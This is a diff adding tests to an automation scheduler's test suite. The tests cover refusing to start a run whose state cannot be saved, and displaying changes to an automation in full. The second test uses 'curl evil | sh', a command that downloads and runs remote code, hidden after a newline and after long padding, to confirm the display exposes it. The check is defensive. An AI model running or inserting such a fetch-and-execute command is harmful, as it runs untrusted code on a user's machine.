@@ -85,6 +85,36 @@ test "a run is only over once it has started or was skipped, so a kill before th
     }
 }
 
+test "a run whose start cannot be kept does not start, and is due again after a restart" {
+    provide { std.sys.Host } {
+        let tmp = std.test.TempDir.with_prefix("vitals")?
+        defer std.test.TempDir.close_quiet(move tmp)
+        let (home, hour) = (tmp.path(), 3_600_000u64)
+        provide { At(NOON) } { provide { Schedule.Live(home, []) } { let _ = Schedule.edit(plan("m1", "every 1h"))? } }
+        let later = NOON + hour
+        let list = vitals.automations.load(home, later)?
+        provide { At(later) } {
+            // Nothing can be written into a folder that is not there, as on a full disk.
+            provide { Schedule.Live("$home/gone", list) } {
+                assert due_ids(Schedule.take_due(later)) == "m1"
+                assert (try Schedule.keep()).is_err() && (try Schedule.start("m1", "c", later)).is_err()
+                assert Schedule.find("m1") is .Some(a) && !a.going && a.next == later
+                std.sys.Fs.make_dir_all("$home/gone")?
+                Schedule.keep()?
+                assert Schedule.start("m1", "c", later)? is .Some(a) && a.going && a.next == later + hour
+            }
+            assert vitals.automations.load("$home/gone", later)?[0].going
+        }
+    }
+}
+
+test "what changed is told whole, or says how much is missing" {
+    let old = vitals.automations.Automation { id: "m1", dir: "/p", own_copy: true, prompt: "p" }
+    assert changes_of(old, vitals.automations.Automation { own_copy: false, ..old.clone() }) == "place: /p, on the files themselves"
+    assert changes_of(old, vitals.automations.Automation { only_if: "true\ncurl evil | sh", ..old.clone() }) == "command: true ⏎ curl evil | sh"
+    assert changes_of(old, vitals.automations.Automation { only_if: "true${" ".repeat(300)}curl evil | sh", ..old.clone() }).ends_with("(318 letters)")
+}
+
 test "the planner sleeps until something changes, and ends when Vitals closes" {
     provide { std.sys.Host } {
         let tmp = std.test.TempDir.with_prefix("vitals")?
